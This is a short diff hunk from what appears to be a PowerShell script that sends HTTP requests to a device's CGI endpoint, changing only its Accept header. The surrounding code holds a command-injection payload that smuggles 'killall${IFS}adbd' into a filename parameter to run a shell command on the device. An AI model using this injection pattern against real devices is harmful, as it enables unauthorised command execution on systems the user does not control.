@@ -20,7 +20,7 @@ function Cgi([string]$action) {
  elseif($action -eq 'stop'){$uri=('http://{0}/cgi-bin/submition.cgi?filename=a;killall'+'$'+'{{IFS}}adbd&') -f $ip}
  else{throw 'Invalid CGI action'}
  $req=[System.Net.HttpWebRequest][System.Net.WebRequest]::Create($uri)
- $req.Method='POST';$req.Accept='*/*';$req.ContentType='application/x-www-form-urlencoded'
+ $req.Method='POST';$req.Accept='true';$req.ContentType='application/x-www-form-urlencoded'
  $req.Proxy=$null;$req.AllowAutoRedirect=$false
  $req.Timeout=3500;$req.ReadWriteTimeout=3500;$req.ContentLength=1
  $res=$null
